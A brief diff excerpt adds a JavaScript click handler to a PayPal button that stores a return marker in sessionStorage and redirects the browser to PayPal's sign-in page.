+$('paypalbtn').addEventListener('click', ()=>{
+  sessionStorage.setItem('tb_return', JSON.stringify({site:'paypal'}));
+  window.location.href = 'https://www.paypal.com/signin';
 });
 </script>
 </body>
